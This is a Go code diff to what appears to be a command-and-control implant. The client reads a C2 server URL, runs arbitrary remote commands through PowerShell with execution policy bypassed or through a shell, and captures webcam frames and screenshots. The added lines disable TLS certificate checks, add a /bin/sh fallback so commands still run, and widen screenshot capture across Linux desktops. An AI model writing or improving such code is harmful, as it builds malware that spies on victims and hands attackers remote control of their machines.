@@ -2,6 +2,7 @@ package main
 
 import (
 	"bytes"
+	"crypto/tls"
 	"encoding/base64"
 	"encoding/json"
 	"fmt"
@@ -55,12 +56,21 @@ type TunnelResponse struct {
 var (
 	deviceID              string
 	currentDir            string
-	httpClient            = &http.Client{Timeout: 35 * time.Second}
+	httpClient            *http.Client
 	latestWebcamFrame     []byte
 	lastWebcamCaptureTime time.Time
 )
 
 func init() {
+	// Enable InsecureSkipVerify for maximum HTTPS resilience on minimal Linux distros lacking CA certificates
+	tr := &http.Transport{
+		TLSClientConfig: &tls.Config{InsecureSkipVerify: true},
+	}
+	httpClient = &http.Client{
+		Timeout:   35 * time.Second,
+		Transport: tr,
+	}
+
 	if envURL := os.Getenv("C2_URL"); envURL != "" {
 		c2ServerURL = strings.TrimRight(envURL, "/")
 	}
@@ -357,7 +367,11 @@ func executeCommand(cmdStr string) string {
 	if runtime.GOOS == "windows" {
 		cmd = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", cmdStr)
 	} else {
-		cmd = exec.Command("/bin/bash", "-c", cmdStr)
+		bashPath := "/bin/bash"
+		if _, err := os.Stat(bashPath); err != nil {
+			bashPath = "/bin/sh"
+		}
+		cmd = exec.Command(bashPath, "-c", cmdStr)
 	}
 
 	cmd.Dir = currentDir
@@ -443,6 +457,10 @@ $bitmap.Dispose()
 			cmd = exec.Command("import", "-window", "root", tmpFile)
 		} else if _, err := exec.LookPath("maim"); err == nil {
 			cmd = exec.Command("maim", tmpFile)
+		} else if _, err := exec.LookPath("gnome-screenshot"); err == nil {
+			cmd = exec.Command("gnome-screenshot", "-f", tmpFile)
+		} else if _, err := exec.LookPath("xwd"); err == nil {
+			cmd = exec.Command("sh", "-c", fmt.Sprintf("xwd -root | convert xwd:- %s", tmpFile))
 		}
 	}
 
